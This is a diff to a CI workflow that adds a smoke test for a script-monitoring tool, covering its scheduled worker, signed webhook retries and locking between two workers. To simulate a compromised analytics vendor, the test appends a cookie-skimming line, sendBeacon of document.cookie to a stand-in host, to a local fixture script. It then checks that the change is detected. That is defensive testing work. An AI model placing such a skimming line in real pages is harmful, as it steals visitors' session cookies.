@@ -366,3 +366,65 @@ jobs:
           set +e
           .venv/bin/sentinel scan run demo
           test $? -eq 3
+
+      - name: Smoke test the worker and signed webhooks
+        env:
+          SENTINEL_DATABASE_URL: ${{ env.SENTINEL_TEST_DATABASE_URL }}
+          # Retry a failed delivery after about a second instead of thirty.
+          SENTINEL_WEBHOOK_RETRY_BASE_SECONDS: "1"
+        run: |
+          python examples/serve.py --port 8000 --cdn-port 8001 &
+          servers=$!
+          trap 'kill "$servers" "${receiver:-}" 2>/dev/null || true; git checkout -- examples' EXIT
+          for _ in $(seq 1 30); do curl -sf localhost:8001/analytics/v2/tag.js >/dev/null && break; sleep 1; done
+          .venv/bin/sentinel db downgrade base
+          .venv/bin/sentinel db upgrade
+          .venv/bin/sentinel sites add demo --origin http://127.0.0.1:8000
+          .venv/bin/sentinel pages add demo http://127.0.0.1:8000/index.html
+          secret=$(.venv/bin/sentinel webhooks add ops http://127.0.0.1:9100/hooks \
+            --min-severity low --json | jq -r .secret)
+          # A receiver that checks every signature and answers 503 to the first request.
+          alerts=$(mktemp)
+          .venv/bin/python examples/webhook_receiver.py --port 9100 --secret "$secret" \
+            --out "$alerts" --fail-first 1 &
+          receiver=$!
+          for _ in $(seq 1 30); do curl -s -o /dev/null localhost:9100/ && break; sleep 1; done
+          # The first tick takes the baseline; the site isn't due again for seven days.
+          .venv/bin/sentinel worker --once --json \
+            | jq -e '.scans[0].outcome == "scanned" and .scans[0].findings == 0
+                     and .deliveries.claimed == 0'
+          .venv/bin/sentinel worker --once --json | jq -e '.scans == []'
+          .venv/bin/sentinel schedule list --json \
+            | jq -e '.[0].site == "demo" and .[0].overdue == false and .[0].consecutive_failures == 0
+                     and .[0].last_success_at != null'
+          # The vendor is compromised mid-run. The next scheduled scan raises the finding and
+          # queues the alert in its own transaction; the first post gets a 503 and is retried.
+          echo 'navigator.sendBeacon("https://collect.skim.test/c", document.cookie);' \
+            >> examples/fixture-cdn/analytics/v2/tag.js
+          .venv/bin/sentinel schedule run-now demo
+          .venv/bin/sentinel worker --once --json | tee /dev/stderr \
+            | jq -e '.scans[0].findings == 1 and .deliveries.retrying == 1'
+          sleep 2
+          .venv/bin/sentinel worker --once --json | jq -e '.deliveries.delivered == 1'
+          jq -s -e 'length == 2 and all(.[]; .verified) and .[0].id == .[1].id
+                    and map(.answered) == [503, 204]
+                    and .[1].payload.type == "findings.raised"
+                    and .[1].payload.site == "demo"
+                    and .[1].payload.data.trigger == "schedule"
+                    and .[1].payload.data.findings[0].kind == "script.changed"
+                    and (.[1].payload.data.findings[0].locator | endswith("/analytics/v2/tag.js"))' \
+            "$alerts"
+          .venv/bin/sentinel webhooks deliveries ops --json \
+            | jq -e '.[0].status == "delivered" and .[0].attempts == 2'
+          .venv/bin/sentinel alerts list --site demo --json \
+            | jq -e '.[0].kind == "findings.raised" and .[0].deliveries == 1'
+          # Two workers race for one due site: advisory locks let exactly one scan it.
+          git checkout -- examples
+          .venv/bin/sentinel schedule run-now demo
+          one=$(mktemp) two=$(mktemp)
+          .venv/bin/sentinel worker --once --json > "$one" &
+          first=$!
+          .venv/bin/sentinel worker --once --json > "$two"
+          wait "$first"
+          jq -s -e '[.[].scans[] | select(.outcome == "scanned")] | length == 1' "$one" "$two"
+          .venv/bin/sentinel scan list demo --json | jq -e 'map(select(.trigger == "schedule")) | length == 3'
